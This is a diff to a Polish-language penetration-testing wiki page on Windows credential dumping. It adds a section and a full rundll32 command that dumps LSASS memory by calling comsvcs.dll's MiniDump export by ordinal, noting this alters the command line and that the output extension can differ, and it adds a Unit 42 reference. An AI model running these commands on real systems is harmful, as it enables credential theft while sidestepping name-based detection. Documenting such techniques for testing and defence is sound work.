@@ -96,6 +96,12 @@ rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 
 **Możesz zautomatyzować ten proces za pomocą** [**lssasy**](https://github.com/Hackndo/lsassy).
 
+**Wywołanie oparte na numerze porządkowym:** `rundll32.exe` może wywołać ten sam eksport `comsvcs.dll` jako `#+000024`, zamiast podawać nazwę `MiniDump`. W opisywanym przypadku `tasklist` i `find` wskazały PID procesu LSASS. Zmienia to wiersz polecenia, a nie wymagany dostęp do zrzutu pamięci LSASS. Plik wyjściowy nie musi mieć rozszerzenia `.dmp`.<sup>[[19]](#references)</sup>
+
+```cmd
+rundll32.exe C:\Windows\System32\comsvcs.dll,#+000024 <lsass_pid> C:\Windows\Temp\lsass.dmp full
+```
+
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Zrzucanie lsass za pomocą Menedżera zadań**
 
 1. Kliknij prawym przyciskiem myszy pasek zadań, a następnie kliknij pozycję Menedżer zadań.
@@ -559,9 +565,6 @@ Oznacza to, że **powiązanie sprzętowe uniemożliwia eksport poza urządzenie,
 - Generuj alerty o **zrzutach pamięci Chrome'a** lub podejrzanym dostępie międzyprocesowym do pamięci.
 - Zbadaj powtarzające się monity o **kod PIN odzyskiwania Google Password Manager** lub nieoczekiwane ponowne rejestrowanie.
 - Pamiętaj, że wartość WebAuthn **`signCount`** często nie jest przydatna w przypadku zsynchronizowanych kluczy dostępu, ponieważ może pozostać stała, przez co klasyczne wykrywanie klonów jest mało skuteczne.
-
-
-
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
 - [1] [Unit 42 – Dochodzenie w sprawie wieloletnich, niewykrytych operacji wymierzonych w sektory o wysokiej wartości](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
@@ -582,4 +585,4 @@ Oznacza to, że **powiązanie sprzętowe uniemożliwia eksport poza urządzenie,
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz – obsługiwane dane wejściowe i szybki start](https://github.com/nikaiw/VMkatz)
 - [18] [0xdf – HTB: Checkpoint](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
-{{#include ../../banners/hacktricks-training.md}}
+- [19] [Unit 42 – QUIC i covert: nowe RAT-y oparte na HTTP/3 atakują rządy Azji Południowo-Wschodniej](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments)
